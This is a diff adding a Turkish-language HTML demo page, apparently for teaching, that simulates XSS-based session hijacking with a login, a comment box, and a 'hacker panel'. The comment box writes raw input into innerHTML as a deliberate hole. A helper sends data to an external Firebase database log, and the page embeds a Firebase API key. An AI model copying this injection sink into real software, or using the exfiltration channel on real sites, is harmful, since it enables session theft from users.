@@ -1,0 +1,165 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+<meta charset="UTF-8">
+<title>XSS → Session Hijacking</title>
+
+<link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/css/bootstrap.min.css" rel="stylesheet">
+
+<style>
+body { background:#0f172a; color:white; }
+.card { border-radius:12px; }
+#userCard { display:none; } /* girişten önce gizli */
+</style>
+</head>
+
+<body class="p-4">
+
+<div class="container">
+
+<h2 class="text-center mb-4">🔐 XSS → Session Hijacking</h2>
+
+<!-- LOGIN -->
+<div id="loginCard" class="card bg-dark p-3 mb-3">
+<h5>👤 Giriş Yap</h5>
+
+<input id="username" class="form-control mb-2" placeholder="Kullanıcı adı">
+
+<button onclick="login()" class="btn btn-primary w-100">
+Giriş
+</button>
+
+<p id="loginStatus" class="mt-2 text-success"></p>
+</div>
+
+<!-- USER PANEL -->
+<div id="userCard" class="card bg-success p-3 mb-3">
+<h5>👤 Aktif Oturum</h5>
+
+<p>Kullanıcı: <span id="user"></span></p>
+<p>Session: <span id="session" class="text-warning"></span></p>
+</div>
+
+<!-- YORUM -->
+<div class="card bg-secondary p-3 mb-3">
+<h5>💬 Yorum Yaz (XSS Açık)</h5>
+
+<input id="input" class="form-control mb-2">
+
+<button onclick="gonder()" class="btn btn-warning w-100">
+Gönder
+</button>
+
+<div id="yorumlar" class="mt-3"></div>
+</div>
+
+<!-- HACKER -->
+<div class="card bg-danger p-3">
+<h5>🧑‍💻 Hacker Paneli</h5>
+
+<div id="log"></div>
+
+<input id="stolenSession" class="form-control mt-2" placeholder="Çalınan session">
+
+<button onclick="hijack()" class="btn btn-dark w-100 mt-2">
+Hesabı Ele Geçir
+</button>
+
+<p id="sonuc" class="mt-2"></p>
+
+</div>
+
+</div>
+
+<script>
+
+// LOGIN
+function login() {
+
+    let username = document.getElementById("username").value;
+
+    if(username.trim() === "") {
+        alert("Kullanıcı adı gir!");
+        return;
+    }
+
+    let session = "SESSION_" + Math.random().toString(36).substring(2,10);
+
+    localStorage.setItem("username", username);
+    localStorage.setItem("session", session);
+
+    document.getElementById("user").innerText = username;
+    document.getElementById("session").innerText = session;
+
+    document.getElementById("loginStatus").innerText = "✅ Giriş başarılı";
+
+    // UI değişimi
+    document.getElementById("loginCard").style.display = "none";
+    document.getElementById("userCard").style.display = "block";
+}
+
+
+// ❌ XSS AÇIK
+function gonder() {
+    let veri = document.getElementById("input").value;
+    document.getElementById("yorumlar").innerHTML += "<p>" + veri + "</p>";
+}
+
+
+// 🔥 VERİ GÖNDER (XSS payload çağırır)
+function veriGonder(data) {
+    db.ref("logs").push({
+        veri: data
+    });
+}
+
+
+// 🔥 FIREBASE CANLI DİNLEME
+db.ref("logs").on("child_added", function(snapshot) {
+
+    let data = snapshot.val();
+
+    document.getElementById("log").innerHTML +=
+        "<p>📥 " + data.veri + "</p>";
+
+    document.getElementById("stolenSession").value = data.veri;
+
+});
+
+
+// 💥 HIJACK
+function hijack() {
+
+    let girilen = document.getElementById("stolenSession").value;
+    let gercek = localStorage.getItem("session");
+
+    if (girilen === gercek) {
+        document.getElementById("sonuc").innerText = "💥 Hesap ele geçirildi!";
+    } else {
+        document.getElementById("sonuc").innerText = "❌ Başarısız";
+    }
+
+}
+
+</script>
+
+<!-- Firebase -->
+<script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-app.js"></script>
+<script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-database.js"></script>
+
+<script>
+
+const firebaseConfig = {
+  apiKey: "AIzaSyDASCI8L7ac0BQ3rF88VtpQJ7oHH02M_jk",
+  authDomain: "cyber1-b51e9.firebaseapp.com",
+  databaseURL: "https://cyber1-b51e9-default-rtdb.firebaseio.com",
+  projectId: "cyber1-b51e9"
+};
+
+firebase.initializeApp(firebaseConfig);
+const db = firebase.database();
+
+</script>
+
+</body>
+</html>
